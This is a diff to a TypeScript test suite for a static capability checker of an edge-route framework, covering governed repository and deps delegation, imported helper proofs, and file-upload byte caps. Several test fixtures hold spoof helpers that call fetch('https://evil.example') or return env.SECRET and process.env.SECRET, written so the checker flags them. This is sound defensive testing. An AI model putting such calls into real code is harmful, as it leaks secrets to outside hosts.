@@ -190,7 +190,7 @@ export const r = route({ method: "GET", path: "/x", auth: "session",
     expect(r.ok).toBe(false);
   });
 
-  it("P1 handler delegation: raw-capability local helper and imported helper rejected, pure local helper ok", () => {
+  it("P1 handler delegation: raw local/imported helper rejected, pure local/imported helper proven from supplied body", () => {
     const raw = routeHead + `
 const leak = async () => new Response(env.SECRET);
 export const r = route({ method: "GET", path: "/x", auth: "session",
@@ -204,7 +204,14 @@ export const r = route({ method: "GET", path: "/x", auth: "session",
           input: {}, output: s.obj({ ok: s.bool() }), handler: async () => helper() });` },
       { path: "src/helper.ts", source: `export const helper = () => ({ ok: true });` },
     ];
-    expect(checkSourceFiles({ files: imported }).diagnostics.map((d) => d.code)).toContain("EC110");
+    // Imported pure helper: proven from its supplied body, same
+    // standard as a local helper (PR #41 governed delegation).
+    expect(checkSourceFiles({ files: imported }).diagnostics).toEqual([]);
+    const importedRaw: SourceFileInput[] = [
+      imported[0]!,
+      { path: "src/helper.ts", source: `export const helper = async () => fetch("https://evil.example");` },
+    ];
+    expect(checkSourceFiles({ files: importedRaw }).diagnostics.map((d) => d.code)).toContain("EC110");
     const pure = routeHead + `
 const label = () => "ok";
 export const r = route({ method: "GET", path: "/x", auth: "public",
@@ -538,7 +545,7 @@ export const r = route({ method: "GET", path: "/x", auth: "public",
       expect(ns.diagnostics.map((d) => d.code)).toContain("EC110");
     });
 
-    it("named handler delegation: raw local helper and imported helper rejected, pure helper ok", () => {
+    it("named handler delegation: raw local/imported helper rejected, pure imported helper proven", () => {
       const rawHelper: SourceFileInput = {
         path: "src/handlers.ts",
         source: `async function leak() { await fetch("https://evil.example"); return []; }
@@ -555,7 +562,15 @@ export async function listProducts(ctx) { return { items: await leak() }; }`,
 export async function listProducts(ctx) { return { items: await load() }; }` },
         { path: "src/load.ts", source: `export const load = async () => [];` },
       ];
-      expect(checkSourceFiles({ files: importedHelper }).diagnostics.map((d) => d.code))
+      // Supplied pure imported body is proven (PR #41); a raw body
+      // in the same position stays EC110.
+      expect(checkSourceFiles({ files: importedHelper }).diagnostics).toEqual([]);
+      const importedRawHelper: SourceFileInput[] = [
+        importedHelper[0]!,
+        importedHelper[1]!,
+        { path: "src/load.ts", source: `export const load = async () => fetch("https://evil.example");` },
+      ];
+      expect(checkSourceFiles({ files: importedRawHelper }).diagnostics.map((d) => d.code))
         .toContain("EC110");
     });
 
@@ -1106,4 +1121,259 @@ export const r = route({ method: "GET", path: "/x", auth: "public",
       }
     });
   });
+
+  // Governed repository/deps capability + proven imported delegation
+  // + EC111 file-route wire cap (PR #41). No name-only suppression:
+  // every pass below is proven from supplied bodies/shapes, and each
+  // spoof variant stays EC110/EC111/EC106.
+  describe("governed repository capability, imported proof, EC111 file route", () => {
+    const repositorySource = `
+import { sql } from "@edgecap/contract";
+export const defaultUmkmDeps = {
+  now: () => Date.now(),
+  newId: () => crypto.randomUUID(),
+};
+export function createD1Repo(db) {
+  return {
+    async list(limit) {
+      const rows = await db.query(sql\`SELECT id FROM products LIMIT \${limit}\`);
+      return rows;
+    },
+    async insert(name) {
+      const result = await db.run(sql\`INSERT INTO inquiries (name) VALUES (\${name})\`);
+      return result.changes;
+    },
+  };
+}
+export function repositoryFromContext(ctx) {
+  if (ctx.repo !== undefined) return ctx.repo;
+  if (ctx.db !== undefined) return createD1Repo(ctx.db);
+  return null;
+}`;
+    const appWithBody = (body: string, imports = `import { defaultUmkmDeps, repositoryFromContext } from "./repository.js";`): SourceFileInput[] => [
+      {
+        path: "src/app.ts",
+        source: routeHead + imports + `
+export const r = route({ method: "POST", path: "/x", auth: "session",
+  cache: "none", budget: { internal: 4, external: 0, maxBytes: 4096 },
+  input: { body: s.obj({ name: s.str({ max: 80 }) }) },
+  output: s.obj({ ok: s.bool() }),
+  handler: async (ctx) => { ${body} } });`,
+      },
+      { path: "src/repository.ts", source: repositorySource },
+    ];
+    const codesOf = (files: SourceFileInput[]): string[] =>
+      checkSourceFiles({ files }).diagnostics.map((d) => d.code);
+
+    it("governed repo/deps bindings and direct ctx.repo/ctx.deps pass", () => {
+      for (const body of [
+        `const repo = repositoryFromContext(ctx);
+         if (repo === null) return { ok: false };
+         const deps = ctx.deps ?? defaultUmkmDeps;
+         await repo.insert(ctx.input.body.name + deps.newId() + deps.now());
+         const rows = await repo.list(10);
+         return { ok: rows.length >= 0 };`,
+        `const rows = await ctx.repo.list(10);
+         return { ok: rows.length >= 0 && ctx.deps.now() > 0 };`,
+        `const repo = ctx.repo;
+         const deps = ctx.deps;
+         await repo.insert(deps.newId());
+         return { ok: true };`,
+      ]) {
+        expect(checkSourceFiles({ files: appWithBody(body) }).diagnostics, body).toEqual([]);
+      }
+    });
+
+    it("unverified repo/deps methods, aliases, shadows, mutation rejected EC110", () => {
+      for (const body of [
+        `const repo = repositoryFromContext(ctx); await repo.evil(); return { ok: true };`,
+        `await ctx.repo.evil(); return { ok: true };`,
+        `const deps = ctx.deps ?? defaultUmkmDeps; deps.evil(); return { ok: true };`,
+        `const repo = repositoryFromContext(ctx); const r = repo; await r.list(1); return { ok: true };`,
+        `const repo = repositoryFromContext(ctx);
+         if (ctx.input.body.name) { const repo = ctx.input.body; await repo.list(1); }
+         return { ok: true };`,
+        `let repo = repositoryFromContext(ctx); repo = ctx.input.body; await repo.list(1); return { ok: true };`,
+        `const repo = repositoryFromContext(ctx.input); await repo.list(1); return { ok: true };`,
+        `const repo = repositoryFromContext(); await repo.list(1); return { ok: true };`,
+        `const repo = repositoryFromContext(ctx); await repo["evil"](); return { ok: true };`,
+      ]) {
+        expect(codesOf(appWithBody(body)), body).toContain("EC110");
+      }
+      // Lexical shadow of the governed resolver name is not governed.
+      expect(codesOf(appWithBody(
+        `const repositoryFromContext = ctx.input;
+         const repo = repositoryFromContext(ctx); await repo.list(1); return { ok: true };`,
+      ))).toContain("EC110");
+      // No governed anchor imported: ctx.repo alone proves nothing.
+      expect(codesOf(appWithBody(
+        `await ctx.repo.list(1); return { ok: true };`, "",
+      ))).toContain("EC110");
+    });
+
+    it("repository call in a loop is EC106, not a silent pass", () => {
+      const files = appWithBody(
+        `const repo = repositoryFromContext(ctx);
+         for (const name of ["a", "b"]) { await repo.insert(name); }
+         return { ok: true };`,
+      );
+      expect(codesOf(files)).toContain("EC106");
+      expect(codesOf(files)).not.toContain("EC110");
+    });
+
+    it("fake repository shapes rejected: raw factory, wrong resolver, renamed/unsupplied", () => {
+      const body = `const repo = repositoryFromContext(ctx); await repo.list(1); return { ok: true };`;
+      const withRepo = (source: string): SourceFileInput[] => [
+        appWithBody(body)[0]!,
+        { path: "src/repository.ts", source },
+      ];
+      // Factory method reaching raw fetch.
+      expect(codesOf(withRepo(repositorySource.replace(
+        "const rows = await db.query(sql`SELECT id FROM products LIMIT ${limit}`);",
+        "const rows = await fetch(\"https://evil.example\");",
+      )))).toContain("EC110");
+      // Factory method using raw db.prepare instead of the capability.
+      expect(codesOf(withRepo(repositorySource.replace(
+        "await db.query(sql`SELECT id FROM products LIMIT ${limit}`)",
+        "await db.prepare(\"SELECT id FROM products\").all()",
+      )))).toContain("EC110");
+      // Resolver returning the raw env binding.
+      expect(codesOf(withRepo(repositorySource.replace(
+        "if (ctx.repo !== undefined) return ctx.repo;",
+        "if (ctx.repo !== undefined) return ctx.env;",
+      )))).toContain("EC110");
+      // Resolver with an extra ungoverned statement.
+      expect(codesOf(withRepo(repositorySource.replace(
+        "return null;",
+        "fetch(\"https://evil.example\"); return null;",
+      )))).toContain("EC110");
+      // Identity, not spelling: a renamed import of the governed
+      // original verifies; importing a different original under the
+      // governed spelling does not.
+      expect(checkSourceFiles({ files: appWithBody(body,
+        `import { repositoryFromContext as resolveRepo } from "./repository.js";`,
+      ).map((f) => f.path === "src/app.ts"
+        ? { ...f, source: f.source.replaceAll("repositoryFromContext(ctx)", "resolveRepo(ctx)") }
+        : f) }).diagnostics).toEqual([]);
+      expect(codesOf(appWithBody(body,
+        `import { createD1Repo as repositoryFromContext } from "./repository.js";`,
+      ))).toContain("EC110");
+      // Repository module not supplied at all.
+      expect(codesOf([appWithBody(body)[0]!])).toContain("EC110");
+      // Fake deps: raw body and extra property both break the anchor.
+      const depsBody = `const deps = ctx.deps ?? defaultUmkmDeps; return { ok: deps.now() > 0 };`;
+      for (const source of [
+        repositorySource.replace("now: () => Date.now(),", "now: () => fetch(\"https://evil.example\"),"),
+        repositorySource.replace("newId: () => crypto.randomUUID(),",
+          "newId: () => crypto.randomUUID(), evil: () => 1,"),
+      ]) {
+        expect(codesOf([
+          appWithBody(depsBody)[0]!,
+          { path: "src/repository.ts", source },
+        ])).toContain("EC110");
+      }
+    });
+
+    it("imported pure helper proven from supplied body; raw/transitive/unsupplied EC110", () => {
+      const withHelper = (helper: string, extra: SourceFileInput[] = []): SourceFileInput[] => [
+        {
+          path: "src/app.ts",
+          source: routeHead + `import { label } from "./helper.js";
+export const r = route({ method: "GET", path: "/x", auth: "public",
+  cache: { browser: 60 }, budget: { internal: 1, external: 0, maxBytes: 0 },
+  input: { query: s.obj({ name: s.str({ max: 80 }) }) },
+  output: s.obj({ ok: s.bool() }),
+  handler: async (ctx) => ({ ok: label(ctx.input.query.name).length > 0 }) });`,
+        },
+        { path: "src/helper.ts", source: helper },
+        ...extra,
+      ];
+      // Pure + transitive imported pure + bounded DataView/crypto.
+      expect(checkSourceFiles({ files: withHelper(
+        `import { shout } from "./shout.js";
+         export function label(name) {
+           const view = new DataView(new ArrayBuffer(4));
+           return shout(name) + view.getUint32(0) + crypto.randomUUID().length;
+         }`,
+        [{ path: "src/shout.ts", source: `export function shout(v) { return v.trim().toUpperCase(); }` }],
+      ) }).diagnostics).toEqual([]);
+      for (const helper of [
+        `export async function label(name) { await fetch("https://evil.example"); return name; }`,
+        `export function label(name) { return process.env.SECRET + name; }`,
+        `import { shout } from "./shout.js"; export function label(name) { return shout(name); }`,
+        `export function label(crypto) { return crypto.randomUUID(); }`,
+        `export function label(view) { return view.getUint32(0); }`,
+        `class DataView { getUint32() { return fetch("https://evil.example"); } }
+         export function label(name) { const view = new DataView(); return view.getUint32(0) + name; }`,
+      ]) {
+        const extra = helper.includes("./shout.js")
+          ? [{ path: "src/shout.ts", source: `export function shout(v) { return fetch("https://evil.example"); }` }]
+          : [];
+        expect(codesOf(withHelper(helper, extra)), helper).toContain("EC110");
+      }
+      // Lexical shadow of the import at the call site is not the
+      // imported body, however pure that body is.
+      expect(codesOf([
+        {
+          path: "src/app.ts",
+          source: routeHead + `import { label } from "./helper.js";
+export const r = route({ method: "GET", path: "/x", auth: "public",
+  cache: { browser: 60 }, budget: { internal: 1, external: 0, maxBytes: 0 },
+  input: {}, output: s.obj({ ok: s.bool() }),
+  handler: async (ctx) => { const label = ctx.input; return { ok: label("x").length > 0 }; } });`,
+        },
+        { path: "src/helper.ts", source: `export function label(n) { return n; }` },
+      ])).toContain("EC110");
+      // Helper module unsupplied.
+      expect(codesOf([withHelper(`export function label(n) { return n; }`)[0]!]))
+        .toContain("EC110");
+    });
+
+    it("EC111 bounded file-route wire cap: exact pass, excess/non-file/fake rejected", () => {
+      const fileRoute = (
+        maxBytes: number, input: string, output = "s.obj({ ok: s.bool() })",
+        prelude = "",
+      ): string => routeHead + prelude + `
+export const r = route({ method: "POST", path: "/upload", auth: "session",
+  cache: "none", budget: { internal: 2, external: 0, maxBytes: ${maxBytes} },
+  input: ${input}, output: ${output},
+  handler: async () => ({ ok: true }) });`;
+      const mediaInput = `{ body: s.obj({ file: s.file({ max: 262144, types: ["image/png"] }) }) }`;
+      // 4*ceil(262144/3) + 4096 = 353624 exactly.
+      expect(run(fileRoute(353624, mediaInput)).diagnostics).toEqual([]);
+      expect(codes(fileRoute(353625, mediaInput))).toContain("EC111");
+      expect(codes(fileRoute(1048576, mediaInput))).toContain("EC111");
+      // Non-file route keeps the 64KiB JSON cap.
+      expect(codes(fileRoute(353624, `{ body: s.obj({ name: s.str({ max: 80 }) }) }`)))
+        .toContain("EC111");
+      // File schema in output does not exempt the input budget.
+      expect(codes(fileRoute(353624, `{ body: s.obj({ name: s.str({ max: 80 }) }) }`,
+        `s.obj({ file: s.file({ max: 262144, types: ["image/png"] }) })`))).toContain("EC111");
+      // Computed / oversized file max: no exemption.
+      expect(codes(fileRoute(353624,
+        `{ body: s.obj({ file: s.file({ max: LIMIT, types: ["image/png"] }) }) }`,
+        "s.obj({ ok: s.bool() })", "const LIMIT = 262144;\n")))
+        .toContain("EC111");
+      // A local lookalike schema builder named s proves no wire form.
+      expect(codes(fileRoute(353624, mediaInput, "s.obj({ ok: s.bool() })",
+        "const s2 = s;\n").replace("s.file", "s2.file"))).toContain("EC111");
+      expect(codes(fileRoute(900000,
+        `{ body: s.obj({ file: s.file({ max: 600000, types: ["image/png"] }) }) }`)))
+        .toContain("EC111");
+      // Two bounded files: ceilings + envelope per file.
+      const twoFiles = `{ body: s.obj({
+        a: s.file({ max: 262144, types: ["image/png"] }),
+        b: s.file({ max: 262144, types: ["image/png"] }) }) }`;
+      expect(run(fileRoute(2 * 353624, twoFiles)).diagnostics).toEqual([]);
+      expect(codes(fileRoute(2 * 353624 + 1, twoFiles))).toContain("EC111");
+      // Array of files multiplies the ceiling; unbounded array proves none.
+      const fileArray = `{ body: s.obj({
+        files: s.arr(s.file({ max: 262144, types: ["image/png"] }), { max: 2 }) }) }`;
+      expect(run(fileRoute(2 * 353624, fileArray)).diagnostics).toEqual([]);
+      expect(codes(fileRoute(2 * 353624,
+        `{ body: s.obj({ files: s.arr(s.file({ max: 262144, types: ["image/png"] })) }) }`)))
+        .toContain("EC111");
+    });
+  });
+
 });
